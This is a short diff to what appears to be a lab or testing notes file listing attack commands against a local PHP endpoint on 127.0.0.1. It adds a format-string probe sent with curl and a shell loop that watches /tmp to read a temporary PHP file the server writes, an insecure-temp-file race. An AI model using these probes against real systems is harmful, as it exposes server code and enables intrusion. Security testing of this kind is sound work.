@@ -30,4 +30,14 @@ command injection payload
 Format String Attack 
 
 ```
-`curl "http://127.0.0.1:8081/echo.php?input=%p%p%p"`
+curl "http://127.0.0.1:8081/echo.php?input=%p%p%p"
+```
+
+Insecure Temp File Creation 
+
+```
+curl -i http://127.0.0.1:8081/echo.php`
+```
+
+```
+while true; do php_file=$(ls /tmp/php_script_*.php 2>/dev/null); if [ -n "$php_file" ]; then cat "$php_file"; break; fi; sleep 1; done
